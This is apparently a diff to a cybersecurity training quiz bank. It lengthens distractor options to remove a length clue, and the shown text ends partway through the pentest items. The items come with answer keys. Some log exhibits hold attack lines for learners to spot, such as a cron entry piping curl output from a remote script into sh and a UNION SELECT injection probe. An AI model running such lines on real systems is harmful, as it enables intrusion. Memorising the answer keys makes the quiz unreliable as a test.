@@ -32,14 +32,17 @@
  *
  * Difficulty profile per rank (all roles; indicators of how difficulty rises with rank):
  *   rank            n   avg q chars  avg option chars  exhibit  scenario-style  plain recall stem  true-false  multi-select
- *   0 Associate    1003           79                39      18%             38%                13%         11%           16%
- *   1 Professional 1003           85                41      24%             46%                 7%         11%           16%
- *   2 Practitioner 1002           87                43      27%             51%                 6%          8%           17%
- *   3 Architect     996           88                49      31%             54%                 0%          6%           16%
- *   4 Expert        996           96                53      30%             56%                 2%          5%           16%
+ *   0 Associate    1003           79                42      18%             38%                13%         11%           16%
+ *   1 Professional 1003           85                44      24%             46%                 7%         11%           16%
+ *   2 Practitioner 1002           87                45      27%             51%                 6%          8%           17%
+ *   3 Architect     996           88                51      31%             54%                 0%          6%           16%
+ *   4 Expert        996           96                54      30%             56%                 2%          5%           16%
  *   Per rank: Associate 1003, Professional 1003, Practitioner 1002, Architect 996, Expert 996
+ *   avg q chars and avg option chars are exact means (option chars over every option, true/false included);
+ *   scenario-style and plain recall stem are estimates from a stem classification and are not exact counts.
  *   Acronym-letter questions are kept only at rank 0 (49 questions); ranks 1-4 use scenario or judgement questions.
- *   Correct answer is the longest option in 31% of single-answer questions (chance is 25%): a residual length bias.
+ *   Correct answer is the longest option in 25% of single-answer questions (chance is 25%), so length gives no
+ *   overall clue. Per bank: core 22%, generalist 19%, short-form 47% (short term-style options), tricky 24%, variety 28%.
  *
  * -----------------------------------------------------------------
  * IDS 1-1500: Core role bank
@@ -149,7 +152,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 5, rank: 0, role: "soc", topic: "Time Synchronisation", difficulty: "BEGINNER",
     q: "Why must log sources use synchronised clocks?",
-    options: ["So that logs take less disk space on every server, and in every backup","So that nightly backups run faster, and finish before the working day","So that events can be put in order across systems, during an investigation","So that users see the same wallpaper on every company computer"],
+    options: ["So that logs take less disk space on every server, and in every nightly backup copy","So that nightly backups run faster, and finish before the working day","So that events can be put in order across systems, during an investigation","So that users see the same wallpaper on every company computer"],
     correct: 2, why: "Correlating events across systems depends on consistent timestamps, so NTP is a basic logging requirement.",
     hint: "Ordering events."
   },
@@ -206,7 +209,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 13, rank: 0, role: "soc", topic: "DNS Query Review", difficulty: "BEGINNER",
     q: "Which DNS log entry is the most suspicious for a normal office workstation?",
-    options: ["A query for a well known software update site","A long random subdomain of a newly registered domain","A query for the company's own mail server","A query for the internal file server"],
+    options: ["A query for a well known software update site that the workstation checks daily","A long random subdomain of a newly registered domain","A query for the company's own mail server","A query for the internal file server"],
     correct: 1, why: "Long random subdomains on young domains are typical of DNS tunnelling or malware command channels.",
     hint: "Long and random."
   },
@@ -256,7 +259,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 20, rank: 0, role: "soc", topic: "ATT&CK Purpose", difficulty: "BEGINNER",
     q: "What is the MITRE ATT&CK framework mainly used for?",
-    options: ["Scoring the performance of individual SOC staff members","Describing attacker tactics and techniques in a common language","Replacing the need for a firewall on the network edge","Encrypting data in transit between two servers"],
+    options: ["Scoring the performance of individual SOC staff members in quarterly reviews","Describing attacker tactics and techniques in a common language","Replacing the need for a firewall on the network edge","Encrypting data in transit between two servers"],
     correct: 1, why: "ATT&CK is a knowledge base of adversary behaviour used to map detections, hunts and reports.",
     hint: "Common language for behaviour."
   },
@@ -306,7 +309,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 27, rank: 0, role: "soc", topic: "Proxy Log Reading", difficulty: "BEGINNER",
     exhibit: "10:00:01 GET http://intranet.corp/home 200 4120\n10:00:30 GET http://xk2v9.example-cdn.top/a.php?d=Zm9vYg== 200 64\n10:01:00 GET http://xk2v9.example-cdn.top/a.php?d=Zm9vYg== 200 64\n10:01:30 GET http://xk2v9.example-cdn.top/a.php?d=Zm9vYg== 200 64\n10:02:12 GET http://news.example.org/ 200 88211",
     q: "Which proxy log line deserves the closest attention?",
-    options: ["A request to a well known news site","A request to the company intranet home page","A request to the vendor's software update server","Regular small requests to a rare domain with encoded data"],
+    options: ["A request to a well known news site","A request to the company intranet home page","A request to the vendor's software update server during the overnight window","Regular small requests to a rare domain with encoded data"],
     correct: 3, why: "Regular small beacons to a rare domain suggest command and control activity.",
     hint: "Regular beacons."
   },
@@ -327,7 +330,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 30, rank: 0, role: "soc", topic: "Playbook Purpose", difficulty: "BEGINNER",
     q: "What is the main purpose of an incident response playbook?",
-    options: ["To store the backup tapes in a safe place","To give analysts consistent steps for a known incident type","To replace all human judgement during a live incident","To list every employee's phone number and home address"],
+    options: ["To store the backup tapes in a safe place","To give analysts consistent steps for a known incident type","To replace all human judgement during a live incident","To list every employee's phone number and home address for the response team"],
     correct: 1, why: "Playbooks make responses repeatable and faster, with room for judgement where needed.",
     hint: "Think about repeatability between analysts."
   },
@@ -464,7 +467,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 49, rank: 0, role: "soc", topic: "Strong Password Habits", difficulty: "BEGINNER",
     q: "Which habit gives the best protection for a personal work password?",
-    options: ["A password that is shared with a trusted colleague for cover","A password based on the name of the user and the year","The same short password reused on every work and home site","A long unique passphrase kept in the approved password manager"],
+    options: ["A password that is shared with a trusted colleague for cover during holidays","A password based on the name of the user and the year","The same short password reused on every work and home site","A long unique passphrase kept in the approved password manager"],
     correct: 3, why: "Length and uniqueness resist guessing and reuse attacks.",
     hint: "Long and unique."
   },
@@ -524,7 +527,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 57, rank: 1, role: "soc", topic: "Persistence by Scheduled Task", difficulty: "INTERMEDIATE",
     exhibit: "EventID 4698 TaskName: \\Updater TaskContent: <Exec><Command>C:\\Users\\Public\\Temp\\u.ps1</Command></Exec> SubjectUserName: helpdesk-tmp",
     q: "Which event best supports that an attacker created persistence on a server?",
-    options: ["A scheduled task that runs the vendor's backup agent at night","An update to the monitoring agent installed by the platform team","The patching service restarting automatically after hours","An odd account created a task running a script from a public folder"],
+    options: ["A scheduled task that runs the vendor's backup agent at night","An update to the monitoring agent installed by the platform team during the night","The patching service restarting automatically after hours","An odd account created a task running a script from a public folder"],
     correct: 3, why: "Tasks launching scripts from writable user paths, created by unexpected accounts, are a standard persistence technique.",
     hint: "Odd creator, odd path."
   },
@@ -539,7 +542,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 59, rank: 1, role: "soc", topic: "Application Security", difficulty: "INTERMEDIATE",
     exhibit: "198.51.100.8 - - [02/Mar/2026:10:11:02] \"GET /product.php?id=5%20UNION%20SELECT%20username,password%20FROM%20users-- HTTP/1.1\" 200 5123",
     q: "What does this web server log line most likely show?",
-    options: ["A normal product page visit by a customer","A health check from the load balancer","A file download by a registered customer","A SQL injection attempt on the id parameter"],
+    options: ["A normal product page visit by a customer on a mobile phone","A health check from the load balancer","A file download by a registered customer","A SQL injection attempt on the id parameter"],
     correct: 3, why: "The encoded UNION SELECT in the parameter is a classic injection probe.",
     hint: "Decode the parameter."
   },
@@ -553,14 +556,14 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 61, rank: 1, role: "soc", topic: "Phishing URL Analysis", difficulty: "INTERMEDIATE",
     q: "Which URL is most likely a credential harvesting page for a company that uses login.contoso.com?",
-    options: ["https://login.contoso.com.secure-check.example/signin","https://login.contoso.com/signin?redirect=portal","https://contoso.com/login/help/reset","https://www.contoso.com/about/careers"],
+    options: ["https://login.contoso.com.secure-check.example/signin","https://login.contoso.com/signin?redirect=portal&lang=en-GB","https://contoso.com/login/help/reset","https://www.contoso.com/about/careers"],
     correct: 0, why: "The real registrable domain is secure-check.example, with the company name placed in front to deceive readers.",
     hint: "Read the domain from the right."
   },
   {
     id: 62, rank: 1, role: "soc", topic: "SOAR Automation Risk", difficulty: "INTERMEDIATE",
     q: "A team wants SOAR to disable any account that triggers an impossible travel alert. What is the BEST view?",
-    options: ["Avoid automation, as analysts are always more reliable","Automate fully, as response speed matters most","Automate with safeguards such as VPN exclusions and approval for admins","Disable accounts only after three alerts have been seen for the user"],
+    options: ["Avoid automation, as analysts are always more reliable","Automate fully, as response speed matters most","Automate with safeguards such as VPN exclusions and approval for admins","Disable accounts only after three alerts have been seen for the same user in a day"],
     correct: 2, why: "Avoiding automation is the runner-up because it prevents mistakes, but it is slow; guarded automation balances speed and business impact.",
     hint: "Automate with guard rails."
   },
@@ -640,7 +643,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 73, rank: 1, role: "soc", topic: "Email Rule Compromise", difficulty: "INTERMEDIATE",
     exhibit: "Operation: New-InboxRule User: cfo@contoso.com Parameters: SubjectContainsWords=invoice,payment MoveToFolder=RSS Feeds MarkAsRead=True",
     q: "Which audit log entry most strongly indicates business email compromise?",
-    options: ["A gradual increase in the mailbox size over the quarter","A calendar invitation accepted by the finance manager","A user changing the colour theme of their mailbox","A new rule hiding replies about invoices in an RSS folder"],
+    options: ["A gradual increase in the mailbox size over the quarter as attachments build up","A calendar invitation accepted by the finance manager","A user changing the colour theme of their mailbox","A new rule hiding replies about invoices in an RSS folder"],
     correct: 3, why: "Attackers hide replies about payments with rules that move or delete matching messages.",
     hint: "Hide the replies."
   },
@@ -696,7 +699,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 81, rank: 1, role: "soc", topic: "Cloud Console Login", difficulty: "INTERMEDIATE",
     q: "A cloud audit log shows a console login without MFA by a break-glass account at 4 a.m. What is the best response?",
-    options: ["Turn off logging for it to reduce alert noise","Validate it with the approval record and treat it as an incident if absent","Delete the account to prevent any further misuse","Ignore it, as break-glass accounts are allowed to skip controls"],
+    options: ["Turn off logging for it to reduce alert noise","Validate it with the approval record and treat it as an incident if absent","Delete the account to prevent any further misuse","Ignore it, as break-glass accounts are allowed to skip controls at any time of day"],
     correct: 1, why: "Break-glass use is allowed only under approval, so every use must be validated.",
     hint: "Validate every use."
   },
@@ -739,14 +742,14 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 87, rank: 1, role: "soc", topic: "Linux Cron Persistence", difficulty: "INTERMEDIATE",
     exhibit: "*/5 * * * * root curl -s http://203.0.113.45/x.sh | sh\n0 2 * * 0 root /usr/sbin/logrotate /etc/logrotate.conf\n30 1 * * * postgres /usr/local/bin/backup_db.sh",
     q: "Which finding on a Linux server most suggests persistence?",
-    options: ["A new cron entry fetching and running a script from a remote host","A cron job that rotates logs weekly as configured by the vendor","A cron job that backs up the database every night","A cron job that runs the antivirus signature update"],
+    options: ["A new cron entry fetching and running a script from a remote host","A cron job that rotates logs weekly as configured by the vendor at install time","A cron job that backs up the database every night","A cron job that runs the antivirus signature update"],
     correct: 0, why: "Cron entries that pull and run remote scripts are a simple, common persistence mechanism.",
     hint: "Remote script, scheduled."
   },
   {
     id: 88, rank: 1, role: "soc", topic: "Cryptography", difficulty: "INTERMEDIATE",
     q: "Logon events show an admin account authenticating with NTLM from a workstation it has never used, with no preceding password logon. What is the BEST conclusion?",
-    options: ["A failure of the domain controller clock that skewed times","A user typing the wrong password, and no action is needed","Normal use, as admins log on to many machines","Likely pass-the-hash, so isolate the source host and reset the account"],
+    options: ["A failure of the domain controller clock that skewed times and broke the ticket checks","A user typing the wrong password, and no action is needed","Normal use, as admins log on to many machines","Likely pass-the-hash, so isolate the source host and reset the account"],
     correct: 3, why: "Normal use is the runner-up since admins do move around, but NTLM network logons without a password event from a new host fit credential reuse.",
     hint: "New host, NTLM, no password logon."
   },
@@ -798,7 +801,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 95, rank: 1, role: "soc", topic: "DNS Log Review", difficulty: "INTERMEDIATE",
     exhibit: "host=10.8.2.31 query=a9f3kx0q7vb2m1zt8w4c.cdn-sync.example.net TXT\nhost=10.8.2.31 query=p0e8r5y2u7i3o1l6k9j4.cdn-sync.example.net TXT\nhost=10.8.2.31 query=q2w3e4r5t6y7u8i9o0p1.cdn-sync.example.net TXT",
     q: "What does this DNS log suggest about the host?",
-    options: ["A user browsing popular news websites at lunch time","Normal lookups for the company intranet servers","Possible tunnelling with very long random subdomains","A software vendor checking for the latest update"],
+    options: ["A user browsing popular news websites at lunch time on a phone","Normal lookups for the company intranet servers","Possible tunnelling with very long random subdomains","A software vendor checking for the latest update"],
     correct: 2, why: "Long high-entropy subdomains in many queries to one domain can carry hidden data.",
     hint: "Look at the names."
   },
@@ -812,7 +815,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 97, rank: 1, role: "soc", topic: "Email Gateway Block Rule", difficulty: "INTERMEDIATE",
     q: "A phishing campaign uses many sender domains but one link host. What is the most effective block?",
-    options: ["Block each sender domain one at a time as they are seen","Block the shared link host at the web proxy, and mail gateway","Remove the mail gateway from the network path","Ask users to stop opening email on Fridays"],
+    options: ["Block each sender domain one at a time as they are seen in user reports","Block the shared link host at the web proxy, and mail gateway","Remove the mail gateway from the network path","Ask users to stop opening email on Fridays"],
     correct: 1, why: "Blocking the common element covers all variants of the campaign.",
     hint: "Common element."
   },
@@ -834,7 +837,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 100, rank: 1, role: "soc", topic: "Handover Quality Exhibit", difficulty: "INTERMEDIATE",
     exhibit: "Handover 22:00\nINC-4410 phishing campaign - ongoing\nINC-4415 malware on laptop - ?\nINC-4417 VPN anomaly - see ticket\nNotes: busy night, good luck",
     q: "What is missing from this shift handover note?",
-    options: ["Current status next steps and owners for the open incidents","The colour theme of the ticketing tool","The names of the analysts who finished their shifts","The weather forecast for the next working day"],
+    options: ["Current status next steps and owners for the open incidents","The colour theme of the ticketing tool","The names of the analysts who finished their shifts and the time each one left","The weather forecast for the next working day"],
     correct: 0, why: "A handover must let the next shift continue without delay.",
     hint: "Status and next steps."
   },
@@ -986,7 +989,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 121, rank: 2, role: "soc", topic: "Authentication Log Source", difficulty: "ADVANCED",
     q: "Which log should be reviewed to see whether an attacker used a stolen Kerberos ticket from another host?",
-    options: ["Web proxy logs sorted by website category","DHCP server logs showing recently leased addresses","Domain controller security logs for the account's ticket requests","Printer logs from the print server in the head office"],
+    options: ["Web proxy logs sorted by website category","DHCP server logs showing recently leased addresses","Domain controller security logs for the account's ticket requests","Printer logs from the print server in the head office for the same time period"],
     correct: 2, why: "Ticket requests and logons for the account are logged on domain controllers.",
     hint: "Where tickets are issued."
   },
@@ -1129,7 +1132,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 141, rank: 2, role: "soc", topic: "Lateral Movement Detection", difficulty: "ADVANCED",
     exhibit: "14:02:11 4624 type=3 src=WS-221 dst=SRV-APP01 user=svc-backup\n14:02:19 4624 type=3 src=WS-221 dst=SRV-DB02 user=svc-backup\n14:02:26 4624 type=3 src=WS-221 dst=SRV-FS03 user=svc-backup\n14:02:35 4624 type=3 src=WS-221 dst=DC01 user=svc-backup",
     q: "Which event sequence best indicates lateral movement?",
-    options: ["One administrator logging in to a single server during the day","A new remote login from a workstation to many servers in minutes","A server restarting after the monthly patch window","A user signing in to email from the office network"],
+    options: ["One administrator logging in to a single server during the day to apply a patch","A new remote login from a workstation to many servers in minutes","A server restarting after the monthly patch window","A user signing in to email from the office network"],
     correct: 1, why: "One host reaching many others in a short time with remote logons is typical of an intruder moving through the network.",
     hint: "One source, many targets."
   },
@@ -1173,7 +1176,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 147, rank: 2, role: "soc", topic: "Proxy Log Interpretation", difficulty: "ADVANCED",
     exhibit: "10:47:02 10.4.8.41 POST https://files-share-x.example.org/up 200 bytes_out=1,842,331,904 category=uncategorised\n10:31:10 10.4.8.41 GET https://update.vendor.com/patch.cab 200 bytes_in=4,120,500 category=software",
     q: "What does this proxy log suggest?",
-    options: ["A user downloading a normal software patch from a vendor","A workstation sending a large upload to an unknown external site","A scheduled antivirus signature update","A browser loading the company website for staff"],
+    options: ["A user downloading a normal software patch from a vendor's official update site","A workstation sending a large upload to an unknown external site","A scheduled antivirus signature update","A browser loading the company website for staff"],
     correct: 1, why: "A large outbound transfer to an unfamiliar site may indicate data theft.",
     hint: "Direction and size."
   },
@@ -1194,7 +1197,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 150, rank: 2, role: "soc", topic: "Metrics for SOC Quality", difficulty: "ADVANCED",
     q: "Which metric best shows detection quality?",
-    options: ["The share of alerts that are confirmed as real incidents","The total number of alerts received in the month","The number of analysts on shift each night","The number of dashboards on the wall"],
+    options: ["The share of alerts that are confirmed as real incidents","The total number of alerts received in the month across every detection tool","The number of analysts on shift each night","The number of dashboards on the wall"],
     correct: 0, why: "Precision tells you whether alerts are worth the analysts' time.",
     hint: "Precision."
   },
@@ -1396,7 +1399,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 178, rank: 3, role: "soc", topic: "SOC Maturity Roadmap", difficulty: "EXPERT",
     q: "What should come first in a SOC maturity roadmap?",
-    options: ["Buy the most advanced tool on the market before anything else","Rename the SOC","Hire a famous analyst from a well known competitor company","Define services and priority threats with measurable outcomes"],
+    options: ["Buy the most advanced tool on the market before anything else is planned","Rename the SOC","Hire a famous analyst from a well known competitor company","Define services and priority threats with measurable outcomes"],
     correct: 3, why: "A roadmap starts from objectives and risks, then selects capabilities.",
     hint: "Goals first."
   },
@@ -1468,7 +1471,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 188, rank: 3, role: "soc", topic: "Automation Guardrails", difficulty: "EXPERT",
     q: "An automated playbook can isolate endpoints. Which safeguard matters most?",
-    options: ["Let it isolate any host, including domain controllers, without limits","Exclude critical systems or require human approval for them, and log every action","Run it only once a month to reduce risk","Disable logging of automated actions to save storage"],
+    options: ["Let it isolate any host, including domain controllers, without limits or any review step","Exclude critical systems or require human approval for them, and log every action","Run it only once a month to reduce risk","Disable logging of automated actions to save storage"],
     correct: 1, why: "Automation should have guardrails, such as approval for critical assets and full logging, so it cannot cause an outage or act invisibly.",
     hint: "Limits and records."
   },
@@ -1762,7 +1765,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 228, rank: 4, role: "soc", topic: "SOC Investment Review", difficulty: "EXPERT",
     exhibit: "REQUEST: +6 analysts\nJUSTIFICATION: 'we are busy'\nMTTD last year: 41 days",
     q: "A budget request is drafted. Which approach best justifies SOC investment to the board?",
-    options: ["Link investment to reduced risk and measured outcomes such as time to detect and contain","Show the number of alerts handled last year to prove how busy the team has become","List the tools the SOC wants to buy, with vendor claims about the threats they stop","Compare analyst headcount with similar firms and ask to match the industry average"],
+    options: ["Link investment to reduced risk and measured outcomes such as time to detect and contain","Show the number of alerts handled last year to prove how busy the team has become","List the tools the SOC wants to buy, with vendor claims about the many threats each one stops","Compare analyst headcount with similar firms and ask to match the industry average"],
     correct: 0, why: "Boards fund risk reduction, so a request should link spend to outcomes such as time to detect and contain. 'We are busy' and a 41-day detection time do not make that case; counts of alerts, tools or analysts do not either.",
     hint: "Risk reduction."
   },
@@ -1900,7 +1903,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 247, rank: 4, role: "soc", topic: "Dwell Time Review", difficulty: "EXPERT",
     exhibit: "INCIDENT TIMELINE\ninitial access: day 0\nfirst alert: day 41 (not triaged)\ncontainment: day 63",
     q: "The exhibit shows detection timings. Which action reduces dwell time most?",
-    options: ["Shortening patch cycles for all systems, which prevents most intrusions from starting","Adding stronger password complexity rules for all staff and service accounts","Archiving logs for longer so that investigations can look further back after detection","Investing in detection of post-compromise behaviour and shortening triage and escalation delays"],
+    options: ["Shortening patch cycles for all systems, which prevents most intrusions from starting","Adding stronger password complexity rules for all staff and service accounts","Archiving logs for longer so that investigations can look further back after a detection alert fires","Investing in detection of post-compromise behaviour and shortening triage and escalation delays"],
     correct: 3, why: "The alert sat untriaged for 41 days, so dwell time is driven by slow detection and triage. Better detection of post-compromise behaviour and faster escalation cut it; patching or password rules do not.",
     hint: "Time to detect."
   },
@@ -2120,7 +2123,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 278, rank: 0, role: "pentest", topic: "Scoping IP Ranges", difficulty: "BEGINNER",
     q: "The client lists 10.0.0.0/24 in scope. During a scan the tester finds an interesting host at 10.0.1.15. What is the BEST action?",
-    options: ["Do not test it and ask the client whether it should be added","Ignore it silently","Test it as it is probably part of the same company","Scan it lightly first"],
+    options: ["Do not test it and ask the client whether it should be added","Ignore it silently","Test it as it is probably part of the same company and the same internal network","Scan it lightly first"],
     correct: 0, why: "Scanning lightly is the runner-up because it seems harmless, but it is still testing an out-of-scope system without permission.",
     hint: "Ask first."
   },
@@ -2262,7 +2265,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 298, rank: 0, role: "pentest", topic: "Client Contact Plan", difficulty: "BEGINNER",
     q: "Why agree an emergency contact before testing starts?",
-    options: ["To let the tester choose the scope after starting","To give the tester authority over client staff","To avoid telling the client about any findings later","To reach someone quickly if testing causes a problem"],
+    options: ["To let the tester choose the scope after starting","To give the tester authority over client staff","To avoid telling the client about any findings later on","To reach someone quickly if testing causes a problem"],
     correct: 3, why: "A named contact allows fast response to outages or serious discoveries.",
     hint: "Who to call."
   },
@@ -2291,7 +2294,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 302, rank: 1, role: "pentest", topic: "Rules of Engagement", difficulty: "INTERMEDIATE",
     q: "Testers find a system outside the agreed scope that looks poorly protected. What is the BEST action?",
-    options: ["Test it quietly, and mention it only in the final report","Test it anyway as it could improve the client's security","Ignore it, and never tell the client that it exists","Stop, record it and ask the client for written approval first"],
+    options: ["Test it quietly, and mention it only in the final report as a bonus finding","Test it anyway as it could improve the client's security","Ignore it, and never tell the client that it exists","Stop, record it and ask the client for written approval first"],
     correct: 3, why: "Testing it anyway is the runner-up as it seems helpful, but acting outside scope can be unlawful and breach the contract.",
     hint: "Out of scope."
   },
@@ -2307,7 +2310,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 304, rank: 1, role: "pentest", topic: "Risk Rating Exhibit", difficulty: "INTERMEDIATE",
     exhibit: "Finding: Outdated web framework with a known remote code execution advisory\nAsset: customer-portal (internet-facing)\nData: names, addresses, payment tokens\nCompensating controls: none observed\nCVSS base: 9.8",
     q: "Which factor best explains why this finding is rated Critical?",
-    options: ["The system has a long hostname that is hard to read","The tester used a new tool to detect the issue","An internet-facing system holds regulated customer data","The report has the findings in alphabetical order"],
+    options: ["The system has a long hostname that is hard to read in reports","The tester used a new tool to detect the issue","An internet-facing system holds regulated customer data","The report has the findings in alphabetical order"],
     correct: 2, why: "Rating combines exposure and impact on the asset and its data.",
     hint: "Exposure and impact."
   },
@@ -2378,7 +2381,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 314, rank: 1, role: "pentest", topic: "Compliance vs Security", difficulty: "INTERMEDIATE",
     q: "Why can a passed compliance audit still leave real security gaps?",
-    options: ["Audits always check every system every day without gaps","Compliance means no attacker can ever succeed","Compliance forbids any security testing from taking place","Audits sample controls at a point in time and not every risk"],
+    options: ["Audits always check every system every day without gaps","Compliance means no attacker can ever succeed","Compliance forbids any security testing from taking place during audits","Audits sample controls at a point in time and not every risk"],
     correct: 3, why: "Compliance is a baseline and not a guarantee.",
     hint: "An audit is a snapshot and a sample."
   },
@@ -2400,7 +2403,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 317, rank: 1, role: "pentest", topic: "Patch Prioritisation Exhibit", difficulty: "INTERMEDIATE",
     exhibit: "Patch | Host | Exposure | Issue | Severity | Exploited in the wild\nA | web-gw-01 | Internet-facing | CVE-2025-0001 | CVSS 9.1 | Yes\nB | test-app-04 | Internal | CVE-2024-1234 | CVSS 3.1 | No\nC | printer-12 | Internal | Banner disclosure | Info | -\nD | old-fs-02 | Powered off | CVE-2023-4321 | CVSS 7.5 | -",
     q: "Which patch should the client deploy first according to this list?",
-    options: ["The archived server that is switched off","The printer with an informational banner finding","The internet-facing server with an actively exploited flaw","The test server with a low severity cosmetic issue"],
+    options: ["The archived server that is switched off","The printer with an informational banner finding","The internet-facing server with an actively exploited flaw","The test server with a low severity cosmetic issue on its login page"],
     correct: 2, why: "Exposure plus active exploitation should drive priority.",
     hint: "Exposure and exploitation."
   },
@@ -2458,7 +2461,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 325, rank: 1, role: "pentest", topic: "Cloud Test Authorisation", difficulty: "INTERMEDIATE",
     q: "What is important when testing systems hosted in a third-party cloud?",
-    options: ["Use the provider's account of another customer","Check the provider's policy and get the client's approval","Test first, and ask the provider afterwards","Assume all providers allow any test at any time"],
+    options: ["Use the provider's account of another customer","Check the provider's policy and get the client's approval","Test first, and ask the provider afterwards","Assume all providers allow any test at any time on hosted systems"],
     correct: 1, why: "Provider rules and client approval both apply.",
     hint: "Provider policy."
   },
@@ -2472,7 +2475,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 327, rank: 1, role: "pentest", topic: "Wireless Review Scope", difficulty: "INTERMEDIATE",
     q: "Which scoping question is most important for a wireless assessment?",
-    options: ["Whether the testers prefer day or night work","Which networks and locations the client owns and authorises","Which neighbouring networks look weakest on the street","How many antennas the testers can carry in a bag"],
+    options: ["Whether the testers prefer day or night work","Which networks and locations the client owns and authorises","Which neighbouring networks look weakest when scanned from the street","How many antennas the testers can carry in a bag"],
     correct: 1, why: "Only networks the client owns can be tested.",
     hint: "Ownership."
   },
@@ -2558,7 +2561,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 339, rank: 1, role: "pentest", topic: "TLS Configuration Exhibit", difficulty: "INTERMEDIATE",
     exhibit: "Protocols: TLS 1.3 yes, TLS 1.2 yes, TLS 1.0 yes, SSL 3 no\nCiphers: ECDHE-AES256-GCM yes, RC4 no\nCertificate: trusted CA, valid 214 days\nHSTS: max-age=31536000",
     q: "Which line in this configuration summary should the client fix first?",
-    options: ["Support for modern forward-secret cipher suites","A certificate signed by a trusted authority","HTTP Strict Transport Security with a long lifetime","Support for an obsolete protocol version that is still enabled"],
+    options: ["Support for modern forward-secret cipher suites","A certificate signed by a trusted authority","HTTP Strict Transport Security with a long lifetime and subdomains included","Support for an obsolete protocol version that is still enabled"],
     correct: 3, why: "Obsolete protocol versions weaken the connection and should be disabled.",
     hint: "Look for the old version."
   },
@@ -2587,7 +2590,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 343, rank: 1, role: "pentest", topic: "Scope Exclusion Exhibit", difficulty: "INTERMEDIATE",
     exhibit: "Client: 'Scope = 10.20.0.0/24 and www.example.com'\nTester observation: host 10.30.4.9 responds on the test network (owner unknown)\nIP registry: 10.30.4.9 allocated to HostCo Ltd (third-party provider)\nWritten approval from HostCo: none",
     q: "What should the tester do about the host in this exchange?",
-    options: ["Tell the third party about the weakness before the client","Test it as it looks weak and might be useful to the client","Not test it and ask the client to confirm the scope in writing","Test it quietly, and add it to the report as an extra"],
+    options: ["Tell the third party about the weakness before the client","Test it as it looks weak and might be useful to the client to know about","Not test it and ask the client to confirm the scope in writing","Test it quietly, and add it to the report as an extra"],
     correct: 2, why: "The host belongs to a third party and is not authorised.",
     hint: "Check ownership."
   },
@@ -2601,7 +2604,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 345, rank: 1, role: "pentest", topic: "Remediation Timelines", difficulty: "INTERMEDIATE",
     q: "How should remediation deadlines in a report be chosen?",
-    options: ["Set by the tester without any discussion","The same date for every finding in the report","Shorter for higher risk findings and agreed with owners","Left blank and owners can decide at any point"],
+    options: ["Set by the tester without any discussion","The same date for every finding in the report, whatever its severity","Shorter for higher risk findings and agreed with owners","Left blank and owners can decide at any point"],
     correct: 2, why: "Deadlines should reflect risk and be realistic for the owners.",
     hint: "Match to risk."
   },
@@ -2616,21 +2619,21 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 347, rank: 1, role: "pentest", topic: "Interview Findings", difficulty: "INTERMEDIATE",
     q: "How should information from staff interviews be used in a report?",
-    options: ["As supporting context that is checked against evidence","As the only proof of a technical weakness","As confidential content that is never reported","As a reason to name, and blame the person"],
+    options: ["As supporting context that is checked against evidence","As the only proof of a technical weakness","As confidential content that is never reported to the client in any form","As a reason to name, and blame the person"],
     correct: 0, why: "Interviews guide the work but findings need verification.",
     hint: "Verify."
   },
   {
     id: 348, rank: 1, role: "pentest", topic: "Open Port Review", difficulty: "INTERMEDIATE",
     q: "A web server also exposes a database port to the internet. What is the best recommendation?",
-    options: ["Open more ports to hide the real one","Restrict the database port to the application servers only","Disable the web server, and keep the database open","Leave it open, and change the database name"],
+    options: ["Open more ports to hide the real one","Restrict the database port to the application servers only","Disable the web server, and keep the database open for the application team","Leave it open, and change the database name"],
     correct: 1, why: "Databases should be reachable only from systems that need them.",
     hint: "Restrict access."
   },
   {
     id: 349, rank: 1, role: "pentest", topic: "Test Report Version Control", difficulty: "INTERMEDIATE",
     q: "Why keep versions of a draft report?",
-    options: ["To keep the final report secret from the client","To let different clients see each other's results","To avoid having to correct mistakes","To track changes after client review and show what was agreed"],
+    options: ["To keep the final report secret from the client","To let different clients see each other's results and compare how they did","To avoid having to correct mistakes","To track changes after client review and show what was agreed"],
     correct: 3, why: "Version control gives an audit trail of changes and approvals.",
     hint: "Audit trail."
   },
@@ -2681,7 +2684,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 356, rank: 2, role: "pentest", topic: "Rules for Safe Simulation", difficulty: "ADVANCED",
     q: "Which rule keeps adversary simulation safe for production?",
-    options: ["Running it during peak trading hours without notice","Telling the targets to pretend that nothing is happening","Agreed stop conditions and a named contact who can halt it","No rules and the simulation feels more realistic"],
